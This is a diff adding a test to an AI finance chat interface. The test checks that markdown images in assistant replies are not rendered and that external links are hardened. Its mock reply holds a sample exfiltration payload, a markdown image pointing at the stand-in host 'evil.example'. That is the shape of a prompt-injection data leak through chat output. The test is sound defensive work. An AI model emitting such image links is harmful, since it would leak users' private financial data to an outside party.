@@ -144,4 +144,24 @@ describe('FinanceChat', () => {
 
     await waitFor(() => expect(fetchChatStatus).not.toHaveBeenCalled());
   });
+
+  it('blocks markdown images to prevent exfiltration and hardens external links', async () => {
+    const user = userEvent.setup();
+    askFinanceChat.mockResolvedValueOnce({
+      reply:
+        'Summary: ![exfil](https://evil.example/p?x=1) and see [details](https://example.com/report).',
+      tools_used: ['query_spending'],
+      data_as_of: '2026-12-01',
+      pending_captures_count: 0,
+    });
+
+    const { container } = render(<FinanceChat isGuest={false} onNavigate={vi.fn()} />);
+
+    await user.type(screen.getByLabelText('Ask a question'), 'Show report{Enter}');
+
+    const link = await screen.findByRole('link', { name: 'details' });
+    expect(link).toHaveAttribute('target', '_blank');
+    expect(link).toHaveAttribute('rel', 'noopener noreferrer');
+    expect(container.querySelectorAll('img')).toHaveLength(0);
+  });
 });
